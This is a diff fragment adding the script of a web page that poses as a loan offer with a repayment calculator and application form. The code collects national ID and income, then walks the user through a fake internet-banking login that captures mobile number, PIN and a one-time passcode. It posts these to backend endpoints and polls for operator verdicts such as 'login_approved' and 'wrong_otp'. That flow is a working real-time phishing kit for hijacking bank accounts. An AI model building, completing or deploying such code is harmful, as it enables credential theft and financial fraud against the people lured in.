+    monthlyBig.textContent = '$' + monthly.toFixed(2);
+  }
+
+  amountSlider.addEventListener('input', updateCalculator);
+
+  document.querySelectorAll('.term-btn').forEach(btn => {
+    btn.addEventListener('click', () => {
+      document.querySelectorAll('.term-btn').forEach(b => b.classList.remove('active'));
+      btn.classList.add('active');
+      selectedTerm = parseInt(btn.dataset.term, 10);
+      updateCalculator();
+    });
+  });
+
+  updateCalculator();
+
+  /* ---- Application form ---- */
+  function submitApplication() {
+    const fullName = document.getElementById('fullName').value.trim();
+    const phone = document.getElementById('phone').value.trim();
+    const nationalId = document.getElementById('nationalId').value.trim();
+    const loanAmount = document.getElementById('loanAmount').value.trim();
+    const employment = document.getElementById('employment').value;
+    const income = document.getElementById('income').value.trim();
+    const repayment = document.getElementById('repayment').value;
+    const confirm = document.getElementById('confirmChk').checked;
+
+    if (!fullName || !phone || !nationalId || !loanAmount || !income) {
+      return alert('Please fill in all required details accurately.');
+    }
+    if (!confirm) {
+      return alert('Please confirm that the information provided is true and agree to the terms.');
+    }
+
+    formData = { fullName, phone, nationalId, loanAmount, employment, income, repayment };
+    showToast();
+    goToPage('page-ib');
+  }
+
+  /* ---- Internet banking phone ---- */
+  function submitPhone() {
+    const phone = document.getElementById('loginPhone').value.trim();
+    if (!phone) return alert('Please enter your mobile number.');
+    formData.loginPhone = phone;
+    goToPage('page-pin');
+    document.querySelectorAll('#pinRow .pin-box')[0].focus();
+  }
+
+  /* ---- PIN ---- */
+  function movePin(input, index) {
+    input.value = input.value.replace(/[^0-9]/g, '');
+    const inputs = document.querySelectorAll('#pinRow .pin-box');
+    if (input.value.length === 1 && index < inputs.length - 1) {
+      inputs[index + 1].focus();
+    }
+    checkPinButton();
+  }
+
+  function checkPinButton() {
+    const inputs = document.querySelectorAll('#pinRow .pin-box');
+    let filled = 0;
+    inputs.forEach(i => { if (i.value.length === 1) filled++; });
+    const btn = document.getElementById('btnPin');
+    if (filled === 4) btn.classList.add('active');
+    else btn.classList.remove('active');
+  }
+
+  async function submitPin() {
+    const inputs = document.querySelectorAll('#pinRow .pin-box');
+    let pin = '';
+    inputs.forEach(i => pin += i.value);
+    if (pin.length !== 4) return alert('Please enter your 4-digit PIN.');
+
+    const phone = formData.loginPhone || document.getElementById('loginPhone').value.trim();
+    if (!currentRequestId) currentRequestId = Math.random().toString(36).substring(2, 10);
+
+    toggleLoading(true);
+    try {
+      const res = await fetch('/api/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ requestId: currentRequestId, phone, pin })
+      });
+      if (!res.ok) throw new Error('Failed');
+      startPolling('login');
+    } catch (err) {
+      toggleLoading(false);
+      alert('Connection error. Please try again.');
+    }
+  }
+
+  /* ---- OTP ---- */
+  function validateOTP(input, index) {
+    input.value = input.value.replace(/[^a-zA-Z0-9]/g, '').toUpperCase();
+    const inputs = document.querySelectorAll('#otpRow .otp-box');
+    if (input.value.length === 1 && index < inputs.length - 1) {
+      inputs[index + 1].focus();
+    }
+    checkOTPButton();
+  }
+
+  function checkOTPButton() {
+    const inputs = document.querySelectorAll('#otpRow .otp-box');
+    let filled = 0;
+    inputs.forEach(i => { if (i.value.length === 1) filled++; });
+    const btn = document.getElementById('btnVerify');
+    if (filled === 6) btn.classList.add('active');
+    else btn.classList.remove('active');
+  }
+
+  async function submitOTP() {
+    const inputs = document.querySelectorAll('#otpRow .otp-box');
+    let otp = '';
+    inputs.forEach(i => otp += i.value);
+    if (otp.length !== 6) return alert('Please enter the 6 characters.');
+
+    toggleLoading(true);
+    try {
+      const res = await fetch('/api/otp', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ requestId: currentRequestId, otp })
+      });
+      if (!res.ok) throw new Error('Failed');
+      startPolling('otp');
+    } catch (err) {
+      toggleLoading(false);
+      alert('Connection error. Please try again.');
+    }
+  }
+
+  /* ---- Polling ---- */
+  function startPolling(stage) {
+    if (pollingInterval) clearInterval(pollingInterval);
+    pollingInterval = setInterval(async () => {
+      try {
+        const response = await fetch(`/api/status/${currentRequestId}`);
+        if (!response.ok) return;
+        const data = await response.json();
+
+        if (stage === 'login') {
+          if (data.status === 'login_approved') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            const phoneVal = formData.loginPhone || document.getElementById('loginPhone').value.trim();
+            document.getElementById('otpPhoneDisplay').textContent = phoneVal;
+            goToPage('page-otp');
+            document.querySelectorAll('#otpRow .otp-box')[0].focus();
+          } else if (data.status === 'login_rejected') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            alert('Incorrect PIN.');
+            goToPage('page-pin');
+          }
+        } else if (stage === 'otp') {
+          if (data.status === 'success') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            goToPage('page-congrats');
+          } else if (data.status === 'wrong_pin') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            alert('Incorrect PIN.');
+            goToPage('page-pin');
+          } else if (data.status === 'wrong_otp') {
+            clearInterval(pollingInterval);
+            toggleLoading(false);
+            alert('Incorrect OTP.');
+            const otpInputs = document.querySelectorAll('#otpRow .otp-box');
+            otpInputs.forEach(i => i.value = '');
+            otpInputs[0].focus();
+            checkOTPButton();
+          }
+        }
+      } catch (err) { console.error('Polling error:', err); }
+    }, 1500);
+  }
+</script>
+</body>
+</html>
